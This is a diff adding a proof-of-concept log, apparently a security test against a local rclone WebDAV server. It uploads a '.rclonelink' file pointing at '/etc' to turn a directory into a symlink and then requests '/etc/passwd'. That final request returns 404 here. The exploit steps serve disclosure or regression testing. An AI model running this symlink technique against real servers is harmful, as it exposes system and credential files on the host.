@@ -1,0 +1,16 @@
+== 1. Create an empty directory /poc1062661 (expect 201)
+
+> -X MKCOL http://127.0.0.1:8097/poc1062661
+Created
+[HTTP 201]
+
+== 2. Upload /poc1062661.rclonelink with body /etc (expect 201). rclone replaces the directory with a symlink.
+
+> -X PUT --data-binary /etc http://127.0.0.1:8097/poc1062661.rclonelink
+Created
+[HTTP 201]
+
+== 3. Read /etc/passwd of the server host through /poc1062661/ (expect 200; first line shown)
+
+> GET http://127.0.0.1:8097/poc1062661/passwd
+Not Found[HTTP 404, 9 bytes]
